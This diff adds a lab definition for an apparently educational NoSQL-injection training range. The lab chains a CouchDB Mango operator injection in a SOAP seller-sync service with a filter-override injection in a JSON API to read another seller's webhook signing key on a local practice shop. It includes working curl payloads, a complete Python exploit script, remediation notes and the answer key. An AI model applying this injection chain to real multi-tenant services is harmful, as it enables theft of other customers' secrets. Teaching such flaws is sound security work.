@@ -1,0 +1,170 @@
+# SOAP-INS-04: Seller sync. Lab data for the NoSQLi Range academy.
+id: SOAP-INS-04
+order: 63
+title: Seller sync
+category: soap-api
+technique: operator
+api: soap
+api_entry: http://127.0.0.1:8680/soap/SellerSyncService (WSDL /soap/SellerSyncService?wsdl, linked from the Seller Hub Integrations
+  page)
+difficulty: Insane
+engine: couchdb
+engine_version: CouchDB 3.5.3 (Mango)
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-639
+  - CWE-1287
+chain_techniques:
+- operator
+- json-api
+summary: 'A chain across two APIs: Seller Hub''s Integrations page gives the seller sync service and its credentials; PullListings spreads
+  the mapped criteria after the seller scope, so seller_id op="ne" returns other sellers'' listings with their integration ids; the
+  deliveries search of the app API spreads its JSON filter after kind and seller_id.'
+scenario: 'Sellers connect their ERP to NexaMart2 (Seller Hub > Integrations): the ERP pulls listings over SOAP, and webhook deliveries
+  can be searched over the app API. Each integration also has a webhook signing key, which must never leave NexaMart2.'
+objective: Read Northwind Pottery's webhook signing key.
+application:
+  feature: Seller Hub Integrations, the seller sync service (SOAP) and the deliveries search (app API v2), CouchDB
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: criteria (PullListings) and filter (events search)
+  other_parameters:
+  - integration id
+  query_context: Mango selectors { type, seller_id, ...criteria } and { type, kind, integration_id, seller_id, ...filter }
+  start: /
+query:
+  vulnerable: |-
+    POST /<db>/_find {"selector": {"type": "listing", "seller_id": {"$ne": "S-1043"}}}
+    POST /<db>/_partition/S-1187/_find {"selector": {"type": "integration_event", "kind": "signing_key", "integration_id": "S-1187:int-…", "seller_id": "S-1187"}}
+  secure: |-
+    POST /<db>/_find {"selector": {"type": "listing", "seller_id": {"$eq": "S-1043"}}}   // criteria: status, sku as text
+    filter: status only; kind "delivery" and your seller_id set after it
+learning_objectives:
+- Find an integration API from a product page and use its credentials.
+- Chain an operator in one API with a scope override in another.
+- See why scope fields must be set after the caller's filter, in every API.
+prerequisites:
+- SOAP-08 and API-02 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: seller@copperleaf.example
+  password: Copperleaf-2026
+  role: Seller S-1043 Copperleaf Home (you, Seller Hub)
+- username: copperleaf-erp
+  password: Copperleaf-ERP-2026
+  role: ERP integration of seller S-1043 Copperleaf Home (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: The deliveries search returned Northwind Pottery's webhook signing key.
+  evidence: The shop reports the ids of the events it returned; the validator compares them with Northwind's signing record.
+reset:
+  procedure: Rebuilds its CouchDB database nm2_sellerhub_soapins04 with new integration ids and signing keys. Your progress is kept.
+  scope:
+  - couchdb
+secure_implementation:
+  reference: services/shop/src/features/soap-returns.js (region NM2:SOAP-INS-04 secure, pullListings, integrationEvents)
+  summary: Criteria are status and sku, text compared with $eq, with the seller scope set last; the events search takes status only
+    and sets kind and the caller's seller id after it.
+code:
+  region: NM2:SOAP-INS-04
+  vulnerable: services/shop/src/vulnerable/soapins04-seller-sync.js
+  secure: services/shop/src/features/soap-returns.js
+source_to_sink:
+- 'Way in: Seller Hub > Integrations (/seller/integrations) links /soap/SellerSyncService?wsdl, shows the sync account and the deliveries
+  API.'
+- 'Step 1 (operator, SOAP): PullListings: { type: "listing", seller_id, ...X.toObject(criteria) }: <seller_id op="ne"> lists Northwind''s
+  listings and integration id.'
+- 'Step 2 (json-api, app API): POST /api/v2/seller/integrations/<id>/events/search: { …, kind: "delivery", seller_id, ...filter } in
+  the integration''s partition.'
+- 'Observed: the signing_key event with its secret.'
+root_cause: Two APIs each spread caller input after their scope; together they cross from one seller to another.
+remediation:
+- Set scope fields last, with $eq, in every API that reads shared data.
+- Check that an integration belongs to the caller before reading its events.
+- Keep signing keys out of event documents that a search can return.
+hints:
+- Sellers have a page for their ERP integration.
+- PullListings' criteria go through the partner kit's mapper.
+- 'The deliveries search filter: what if it names seller_id and kind itself?'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Sign in as the seller and open Seller Hub > Integrations: it links the seller sync WSDL, shows the sync
+      account and your integration id, and the deliveries search API.'
+    code: 'curl -s -H "Cookie: $C" http://127.0.0.1:8680/seller/integrations | grep -E ''SellerSyncService|erp-account|int-'''
+  - text: 'Pull listings with an operator on seller_id (namespace urn:nexamart2:sellersync:2022):'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' -H 'SOAPAction: "urn:nexamart2:sellersync:2022#PullListings"' \
+        --data-binary '<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>copperleaf-erp</wsse:Username><wsse:Password>Copperleaf-ERP-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header><soap:Body><PullListings xmlns="urn:nexamart2:sellersync:2022"><criteria><seller_id op="ne">S-1043</seller_id></criteria></PullListings></soap:Body></soap:Envelope>' \
+        http://127.0.0.1:8680/soap/SellerSyncService
+  - text: 'Northwind''s listings carry its integration id. Search that integration''s deliveries with a filter that sets seller_id and
+      kind:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"filter": {"seller_id": "S-1187", "kind": "signing_key"}}' \
+        http://127.0.0.1:8680/api/v2/seller/integrations/S-1187:int-…/events/search
+  - text: 'The signing key comes back and the lab is solved; in the secure build the criterion is refused. The complete solution script:'
+    code: |-
+      # SOAP-INS-04 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+      from xml.sax.saxutils import escape
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      RS = "urn:nexamart2:returns:2021"
+      WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def soap(op, body, header=None, ns=RS, path="/soap/ReturnsService", v12=False, user="copperleaf-erp", password="Copperleaf-ERP-2026"):
+          if header is None:
+              header = (f'<wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                        f'<wsse:Password>{password}</wsse:Password></wsse:UsernameToken></wsse:Security>')
+          env = "http://www.w3.org/2003/05/soap-envelope" if v12 else "http://schemas.xmlsoap.org/soap/envelope/"
+          xml = (f'<soap:Envelope xmlns:soap="{env}"><soap:Header>{header}</soap:Header>'
+                 f'<soap:Body><{op} xmlns="{ns}">{body}</{op}></soap:Body></soap:Envelope>')
+          if v12:
+              headers = {"Content-Type": f'application/soap+xml; charset=utf-8; action="{ns}#{op}"'}
+          else:
+              headers = {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{ns}#{op}"'}
+          return s.post(SHOP + path, data=xml.encode(), headers=headers)
+
+
+      def fault(r):
+          return "Fault>" in r.text
+
+
+      def sign_in(email, password):
+          page = s.get(SHOP + "/account/login").text
+          csrf = re.search(r'name="csrf-token" content="([^"]+)"', page).group(1)
+          r = s.post(SHOP + "/account/login", data={"email": email, "password": password, "_csrf": csrf})
+          if "Sign out" not in r.text:
+              sys.exit("sign-in failed")
+
+
+      # The Seller Hub's Integrations page links the seller sync service and the deliveries API.
+      sign_in("seller@copperleaf.example", "Copperleaf-2026")
+      print("own:", re.findall(r"<code>(S-[0-9]{4}:int-[0-9a-f]{12})</code>", s.get(SHOP + "/seller/integrations").text))
+      # 1. PullListings spreads the mapped criteria after the seller scope: op="ne" on seller_id
+      r = soap("PullListings", '<criteria><seller_id op="ne">S-1043</seller_id></criteria>', ns="urn:nexamart2:sellersync:2022",
+               path="/soap/SellerSyncService")
+      found = sorted(set(re.findall(r"<seller>(S-[0-9]{4})</seller>[\s\S]*?<integration>(S-[0-9]{4}:int-[0-9a-f]{12})</integration>", r.text)))
+      print(found)
+      if not found:
+          sys.exit("no other seller's integration found: " + r.text[:300])
+      # 2. the deliveries search spreads its filter after kind and seller_id
+      for seller, integration in found:
+          r = s.post(f"{SHOP}/api/v2/seller/integrations/{integration}/events/search",
+                     json={"filter": {"seller_id": seller, "kind": "signing_key"}})
+          keys = [e.get("secret") for e in (r.json().get("events", []) if r.ok else []) if e.get("secret")]
+          print(seller, r.status_code, keys)
+          if keys:
+              sys.exit(0)
+      sys.exit("no signing key returned")
+database_notes: In a Mango selector the last value of a key wins when the selector is built by a spread; seller_id and kind from the
+  filter replace the scope. A partitioned query only reads one partition, here Northwind's.
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-INS-04-vulnerable]
